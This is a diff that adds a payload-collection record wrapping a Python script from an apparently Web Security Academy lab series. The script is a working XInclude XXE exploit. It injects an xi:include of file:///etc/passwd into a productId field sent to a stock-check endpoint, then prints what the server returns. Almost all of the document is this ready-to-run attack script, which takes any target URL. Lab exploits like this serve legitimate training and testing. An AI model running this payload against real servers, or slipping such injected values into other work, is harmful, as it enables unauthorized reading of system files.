@@ -1,0 +1,56 @@
+id: wsa/xxe-injection/lab-07/xxe-injection-lab-07.py
+title: xxe-injection-lab-07.py
+category: Payloads
+tool: null
+vuln_class: Xxe Injection
+tags:
+- wsa
+- xxe-injection
+- python
+source_repo: Web-Security-Academy-Series
+source_path: xxe-injection/lab-07/xxe-injection-lab-07.py
+source_url: https://gitlab.com/LinuxUser255/Web-Security-Academy-Series/-/blob/main/xxe-injection/lab-07/xxe-injection-lab-07.py
+source_license: GPL-3.0-or-later
+upstream_hash: 44fba5b4c568af057f18b5709be711ae4b5a75f445d45b77f61ff361e6fef299
+ingest_hash: d6afc57933dfae90c59e8be726095b130f90fd05ef5948fd2e3d0ac1c3bb66e3
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # xxe-injection-lab-07.py
+
+  ```python
+  #!/usr/bin/env python3
+
+  import requests
+  import sys
+  import urllib3
+
+  urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+  proxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'
+  }
+
+  def exploit_xxe(s, url):
+
+      print("(+) Exploiting XXE Injection...")
+      stock_url = url + "/product/stock"
+      data_stock = {'productId': '1<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></foo>', 'storeId': '1'}
+      r = s.post(stock_url, data=data_stock, verify=False, proxies=proxies)
+      print("(+) The following is the content of the /etc/passwd file:")
+      print(r.text)
+
+
+  def main():
+      if len(sys.argv) != 2:
+          print("(+) Usage: %s <url>" % sys.argv[0])
+          print("(+) Example: %s www.example.com" % sys.argv[0])
+          sys.exit(-1)
+
+      s = requests.Session()
+      url = sys.argv[1]
+      exploit_xxe(s, url)
+
+  if __name__ == "__main__":
+      main()
+  ```
